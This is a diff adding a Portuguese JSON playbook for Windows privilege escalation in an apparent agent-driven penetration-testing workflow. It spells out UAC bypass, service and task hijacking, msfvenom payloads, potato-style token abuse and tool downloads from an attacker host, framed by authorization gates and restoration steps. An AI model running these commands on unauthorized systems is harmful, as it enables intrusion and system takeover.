@@ -1,0 +1,316 @@
+{
+  "skill": "privesc-windows",
+  "group": "operations",
+  "routed_by": "artifact",
+  "signals": [],
+  "tier": "forte",
+  "phase": "pos-acesso",
+  "gates": [
+    {
+      "contract_field": "Técnicas permitidas",
+      "applies_when": "sempre; elevação local",
+      "on_missing": "Pare e volte a `engagement-recon`"
+    },
+    {
+      "contract_field": "Persistência e modificações",
+      "applies_when": "Para enviar ferramenta ao host",
+      "on_missing": "Fique nos comandos nativos"
+    },
+    {
+      "contract_field": "Persistência e modificações",
+      "applies_when": "Para vetor que altera serviço, binário, tarefa, registro ou arquivo",
+      "on_missing": "Não altere; registre \"pré-condição presente, não disparada\""
+    },
+    {
+      "contract_field": "Persistência e modificações",
+      "applies_when": "Para parar ou reiniciar um serviço",
+      "on_missing": "Não reinicie; a prova fica para o próximo reinício natural ou fica não disparada"
+    },
+    {
+      "contract_field": "Técnicas permitidas",
+      "applies_when": "Para exploit de CVE",
+      "on_missing": "Não execute; registre como candidato e passe a escolha a `cve-watch`"
+    }
+  ],
+  "recipes": [
+    {
+      "name": "Token: privilégios e grupos",
+      "when": "Passo 2",
+      "cmd": "whoami /priv\nwhoami /groups\nwhoami /all",
+      "rate_param": "",
+      "produces": "Privilégios e integridade do token"
+    },
+    {
+      "name": "Host: versão e domínio",
+      "when": "Passos 2 e 5",
+      "cmd": "systeminfo\nhostname & echo %USERNAME% & echo %PROCESSOR_ARCHITECTURE%\nnet user & net localgroup administrators\nsc query type= service state= all\nschtasks /query /fo LIST /v\ncmdkey /list\nreg query HKLM\\Software\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated\nreg query HKCU\\Software\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated\nreg query HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+      "rate_param": "",
+      "produces": "Build, patches e papel do host"
+    },
+    {
+      "name": "Serviços e contas (CIM)",
+      "when": "Passo 5",
+      "cmd": "Get-CimInstance Win32_Service | Select-Object Name, StartMode, State, StartName, PathName",
+      "rate_param": "",
+      "produces": "Serviços, modo de início e binPath"
+    },
+    {
+      "name": "Serviços (sistemas antigos, WMIC)",
+      "when": "Passo 5",
+      "cmd": ":: sistemas antigos:\nwmic service get name,startname,startmode,pathname",
+      "rate_param": "",
+      "produces": "Serviços por wmic onde não há CIM"
+    },
+    {
+      "name": "Serviços com binPath gravável",
+      "when": "Passo 8",
+      "cmd": "Get-CimInstance Win32_Service |\n  Where-Object { $_.StartMode -eq 'Auto' -and $_.PathName -notmatch '^\\s*\"' -and $_.PathName -match '^[^\"]+ [^\"]*\\.exe' -and $_.PathName -notmatch '^C:\\\\Windows\\\\' } |\n  Select-Object Name, StartName, PathName",
+      "rate_param": "",
+      "produces": "Serviços candidatos a abuso"
+    },
+    {
+      "name": "Serviços graváveis (WMIC, antigos)",
+      "when": "Passo 8",
+      "cmd": ":: sistemas antigos:\nwmic service get name,pathname,startmode | findstr /i \"auto\" | findstr /i /v \"c:\\windows\\\\\" | findstr /i /v \"\"\"",
+      "rate_param": "",
+      "produces": "Serviços candidatos por wmic"
+    },
+    {
+      "name": "Patches instalados",
+      "when": "Passos 5 e 10",
+      "cmd": "Get-HotFix | Sort-Object InstalledOn | Select-Object HotFixID, InstalledOn\nGet-CimInstance Win32_QuickFixEngineering | Select-Object HotFixID, InstalledOn",
+      "rate_param": "",
+      "produces": "Hotfixes para escolha de CVE"
+    },
+    {
+      "name": "Patches (WMIC, antigos)",
+      "when": "Passo 10",
+      "cmd": ":: sistemas antigos:\nwmic qfe get HotFixID,InstalledOn",
+      "rate_param": "",
+      "produces": "Hotfixes por wmic"
+    },
+    {
+      "name": "ACL de arquivo ou pasta (icacls)",
+      "when": "Passo 7",
+      "cmd": "icacls \"C:\\caminho\\do\\arquivo_ou_pasta\"\nsc qc <servico>\nsc sdshow <servico>",
+      "rate_param": "",
+      "produces": "Permissões efetivas no objeto"
+    },
+    {
+      "name": "accesschk: objetos graváveis",
+      "when": "Passo 7",
+      "cmd": "accesschk.exe -accepteula -uwcqv \"%USERNAME%\" *\naccesschk.exe -accepteula -uwdq \"C:\\Program Files\"\naccesschk.exe -accepteula -quvw \"C:\\caminho\\servico.exe\"",
+      "rate_param": "",
+      "produces": "Objetos graváveis pelo usuário"
+    },
+    {
+      "name": "winPEAS: passada automatizada",
+      "when": "Passo 6; envio permitido",
+      "cmd": "winPEASx64.exe quiet\npowershell -ep bypass -c \". .\\PowerUp.ps1; Invoke-AllChecks\"\nSharpUp.exe audit\npowershell -ep bypass -c \". .\\PrivescCheck.ps1; Invoke-PrivescCheck\"",
+      "rate_param": "",
+      "produces": "Lista de candidatos de elevação"
+    },
+    {
+      "name": "Servidor de transferência",
+      "when": "Passo 6",
+      "cmd": "python3 -m http.server 8000 --bind <ip_da_interface_do_alvo>\nimpacket-smbserver pt-<id> . -smb2support -username pt -password '<senha_do_share>'",
+      "rate_param": "",
+      "produces": "Ferramenta servida na interface do alvo"
+    },
+    {
+      "name": "Pasta de prova do engajamento",
+      "when": "Passos 6 e 11",
+      "cmd": "mkdir C:\\Users\\Public\\pt-<id>\ncertutil -urlcache -split -f http://<atacante>:8000/<ferramenta>.exe C:\\Users\\Public\\pt-<id>\\<ferramenta>.exe\npowershell -c \"iwr http://<atacante>:8000/<ferramenta>.exe -OutFile C:\\Users\\Public\\pt-<id>\\<ferramenta>.exe\"\n:: remoção:\nrmdir /s /q C:\\Users\\Public\\pt-<id>\ncertutil -urlcache -split -f http://<atacante>:8000/<ferramenta>.exe delete",
+      "rate_param": "",
+      "produces": "Diretório para o artefato de prova"
+    },
+    {
+      "name": "Versão do host (contexto)",
+      "when": "Passo 9",
+      "cmd": "systeminfo\nreg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v CurrentBuild\nreg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v UBR\nreg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v DisplayVersion",
+      "rate_param": "",
+      "produces": "Build e edição"
+    },
+    {
+      "name": "AlwaysInstallElevated: as duas chaves",
+      "when": "Passo 9",
+      "cmd": "reg query HKLM\\Software\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated\nreg query HKCU\\Software\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+      "rate_param": "",
+      "produces": "HKLM e HKCU do Installer"
+    },
+    {
+      "name": "Gerar MSI de prova",
+      "when": "Passo 9; AlwaysInstallElevated",
+      "cmd": "msfvenom -p windows/x64/exec CMD='cmd /c whoami /all > C:\\Users\\Public\\pt-<id>\\prova.txt' -f msi -o pt-<id>.msi",
+      "rate_param": "",
+      "produces": "MSI que grava whoami /all"
+    },
+    {
+      "name": "Instalar MSI elevado",
+      "when": "Passo 9; item nominal",
+      "cmd": "msiexec /quiet /qn /i C:\\Users\\Public\\pt-<id>\\pt-<id>.msi\ntype C:\\Users\\Public\\pt-<id>\\prova.txt\n:: remoção:\ndel C:\\Users\\Public\\pt-<id>\\pt-<id>.msi C:\\Users\\Public\\pt-<id>\\prova.txt",
+      "rate_param": "",
+      "produces": "Prova de SYSTEM via Installer"
+    },
+    {
+      "name": "UAC: política de consentimento",
+      "when": "Passo 4",
+      "cmd": "reg query HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System /v ConsentPromptBehaviorAdmin\nreg query HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System /v EnableLUA\nreg query HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System /v LocalAccountTokenFilterPolicy",
+      "rate_param": "",
+      "produces": "Configuração de UAC"
+    },
+    {
+      "name": "UAC bypass (ms-settings)",
+      "when": "Passo 4; admin filtrado",
+      "cmd": "reg add HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command /ve /d \"cmd /c whoami /all > C:\\Users\\Public\\pt-<id>\\prova.txt\" /f\nreg add HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command /v DelegateExecute /t REG_SZ /d \"\" /f\nfodhelper.exe\n:: inverso, imediatamente (enquanto a chave existe, abrir Configurações executa o comando):\nreg delete HKCU\\Software\\Classes\\ms-settings /f",
+      "rate_param": "",
+      "produces": "whoami /all como High"
+    },
+    {
+      "name": "Prova de elevação (whoami /all)",
+      "when": "Passo 11",
+      "cmd": "cmd /c whoami /all > C:\\Users\\Public\\pt-<id>\\prova.txt",
+      "rate_param": "",
+      "produces": "Arquivo de prova com SYSTEM ou High"
+    },
+    {
+      "name": "Conferir serviço (sc qc)",
+      "when": "Passos 7-8",
+      "cmd": "sc qc <servico>\nsc query <servico>",
+      "rate_param": "",
+      "produces": "binPath e conta do serviço"
+    },
+    {
+      "name": "Serviço: trocar binPath (com original)",
+      "when": "Passo 8; item nominal",
+      "cmd": "sc config <servico> binPath= \"cmd /c whoami /all > C:\\Users\\Public\\pt-<id>\\prova.txt\"\nsc stop <servico>\nsc start <servico>\n:: inverso, imediatamente:\nsc config <servico> binPath= \"<BINARY_PATH_NAME original, com as aspas originais>\"\nsc start <servico>\nsc qc <servico> & sc query <servico>",
+      "rate_param": "",
+      "produces": "Serviço executa o comando de prova"
+    },
+    {
+      "name": "Serviço: binário gravável (com cópia)",
+      "when": "Passo 8; item nominal",
+      "cmd": "copy C:\\Users\\Public\\pt-<id>\\prova-svc.exe \"C:\\Program Files\\Some.exe\"\nsc stop <servico> & sc start <servico>\n:: inverso:\ndel \"C:\\Program Files\\Some.exe\"\nsc start <servico>",
+      "rate_param": "",
+      "produces": "Binário de serviço substituído e restaurado"
+    },
+    {
+      "name": "Gerar executável de serviço",
+      "when": "Passo 8",
+      "cmd": "msfvenom -p windows/x64/exec CMD='cmd /c whoami /all > C:\\Users\\Public\\pt-<id>\\prova.txt' -f exe-service -o prova-svc.exe",
+      "rate_param": "",
+      "produces": "exe que grava whoami /all"
+    },
+    {
+      "name": "Reiniciar serviço (gate)",
+      "when": "Passo 8; interrupção aceita",
+      "cmd": "sc stop <servico>\ncopy \"<caminho>\\svc.exe\" C:\\Users\\Public\\pt-<id>\\svc.exe.orig\ncertutil -hashfile \"<caminho>\\svc.exe\" SHA256\ncopy /y C:\\Users\\Public\\pt-<id>\\prova-svc.exe \"<caminho>\\svc.exe\"\nsc start <servico>\n:: inverso:\nsc stop <servico>\ncopy /y C:\\Users\\Public\\pt-<id>\\svc.exe.orig \"<caminho>\\svc.exe\"\ncertutil -hashfile \"<caminho>\\svc.exe\" SHA256\nsc start <servico>",
+      "rate_param": "",
+      "produces": "Disparo do vetor de serviço"
+    },
+    {
+      "name": "PATH do sistema",
+      "when": "Passo 8",
+      "cmd": "reg query \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Session Manager\\Environment\" /v Path\nicacls \"<diretorio_do_PATH>\"",
+      "rate_param": "",
+      "produces": "Diretórios do PATH para DLL/binário"
+    },
+    {
+      "name": "Tarefas agendadas",
+      "when": "Passo 8",
+      "cmd": "schtasks /query /fo LIST /v | findstr /i /c:\"TaskName\" /c:\"Run As User\" /c:\"Task To Run\"\nicacls \"<script_ou_binario_da_tarefa>\"\nreg query HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+      "rate_param": "",
+      "produces": "Tarefas, conta e gatilho"
+    },
+    {
+      "name": "Tarefa/script: cópia do original",
+      "when": "Passo 8; alteração com cópia",
+      "cmd": "copy \"<script>\" C:\\Users\\Public\\pt-<id>\\script.orig\necho whoami /all ^> C:\\Users\\Public\\pt-<id>\\prova.txt >> \"<script>\"\n:: após o gatilho (ou `schtasks /run /tn \"<tarefa>\"`, se você tiver direito):\ncopy /y C:\\Users\\Public\\pt-<id>\\script.orig \"<script>\"\nfc /b \"<script>\" C:\\Users\\Public\\pt-<id>\\script.orig",
+      "rate_param": "",
+      "produces": "Backup do script da tarefa"
+    },
+    {
+      "name": "Tarefa: prova pelo gatilho",
+      "when": "Passo 8",
+      "cmd": "cmd /c whoami /all > C:\\Users\\Public\\pt-<id>\\prova.txt",
+      "rate_param": "",
+      "produces": "whoami /all gravado pela tarefa"
+    },
+    {
+      "name": "SeImpersonate: token de SYSTEM",
+      "when": "Passo 3; privilégio no token",
+      "cmd": "GodPotato.exe -cmd \"cmd /c whoami /all > C:\\Users\\Public\\pt-<id>\\prova.txt\"\nPrintSpoofer.exe -c \"cmd /c whoami /all > C:\\Users\\Public\\pt-<id>\\prova.txt\"\ntype C:\\Users\\Public\\pt-<id>\\prova.txt",
+      "rate_param": "",
+      "produces": "whoami como SYSTEM por coerção local"
+    },
+    {
+      "name": "SeBackupPrivilege: leitura protegida",
+      "when": "Passo 3",
+      "cmd": "dir C:\\Windows\\System32\\config\n:: esperado: acesso negado\nrobocopy /b /l C:\\Windows\\System32\\config C:\\Users\\Public\\pt-<id>\\nao-criado /njh /njs\n:: /l só lista; com o privilégio, a listagem dos arquivos aparece",
+      "rate_param": "",
+      "produces": "Leitura de arquivo que a ACL nega"
+    },
+    {
+      "name": "Salvar ACL e dono antes de alterar",
+      "when": "Passo 7; alteração com cópia",
+      "cmd": "icacls \"<objeto>\" /save C:\\Users\\Public\\pt-<id>\\acl-orig.txt        :: ACL e dono antes\ntakeown /f \"<objeto>\"\nicacls \"<objeto>\" /grant \"%USERNAME%\":F\n:: inverso:\nicacls \"<pasta_pai>\" /restore C:\\Users\\Public\\pt-<id>\\acl-orig.txt\nicacls \"<objeto>\" /setowner \"<dono_original>\"",
+      "rate_param": "",
+      "produces": "ACL original guardada"
+    }
+  ],
+  "finding": {
+    "emits": true,
+    "reviewer_requires": "O arquivo de prova do engajamento com `whoami /all` mostrando `NT AUTHORITY\\SYSTEM`, ou membro de `Administrators` com integridade `High`, produzido pelo vetor nomeado. Falsos positivos: admin com integridade `Medium` (filtrado por UAC), privilégio `Disabled` não habilitável, ACL gravável em pasta que o serviço não usa, serviço que não reinicia sem gate, AlwaysInstallElevated com só uma das duas chaves em `1`, caminho sem aspas sem diretório gravável no trecho. Valor original (binPath, binário, tarefa, registro) tem de constar no `log.md` antes da escrita, com a restauração registrada, ou o artefato é rejeitado. Usuário criado, conta em administradores, hive ou LSASS despejado não são prova aceita. Reexecuta só leitura."
+  },
+  "exit": "Elevação provada com `whoami /all` e pré-condição no `log.md`, ou cada classe de vetor (token, serviços, DLL/PATH, tarefas e autoruns, instalador, UAC, credenciais, CVE) com veredito e evidência; a tabela de alterações fechada (restaurado ou removido e conferido, ou pendência com caminho e motivo; túnel ou sessão usado pela skill seguinte segue aberto, nomeado) e todo serviço tocado no estado em que foi encontrado. Pedido parcial: o vetor pedido tem veredito; os demais ficam não avaliados. Pare antes se o host ou um serviço ficar instável, em condição de parada, ou quando só restar exploit sem permissão.",
+  "next": [
+    {
+      "when": "SYSTEM ou administrador local obtido",
+      "skill": "post-exploitation"
+    },
+    {
+      "when": "Host é de domínio e o próximo passo é de domínio",
+      "skill": "active-directory"
+    },
+    {
+      "when": "Rede ou serviço interno descobertos",
+      "skill": "pivoting-tunneling"
+    },
+    {
+      "when": "Build e patches pedem escolha de CVE",
+      "skill": "cve-watch"
+    },
+    {
+      "when": "O host é servidor IIS e falta o caminho de entrada pela aplicação ASP.NET",
+      "skill": "aspnet-exploitation"
+    },
+    {
+      "when": "Credencial candidata achada no host",
+      "skill": "post-exploitation"
+    },
+    {
+      "when": "Esgotado",
+      "skill": "progression"
+    },
+    {
+      "when": "Caminho registrado e alterações fechadas",
+      "skill": "report-retest"
+    }
+  ],
+  "manual": {
+    "path": "SKILL.md",
+    "sections": [
+      "Quando usar e quando não usar",
+      "Entrada exigida",
+      "Fluxo de decisão",
+      "Regras e limites",
+      "O que o revisor exige",
+      "Privilégio no token",
+      "Critério de saída",
+      "Próxima skill",
+      "Recursos",
+      "Referências"
+    ]
+  },
+  "sha256_skill": "48e04b57fa047eeb582f024840d71efa0f451a8868db2ba5a75fef9a6a0df72a"
+}
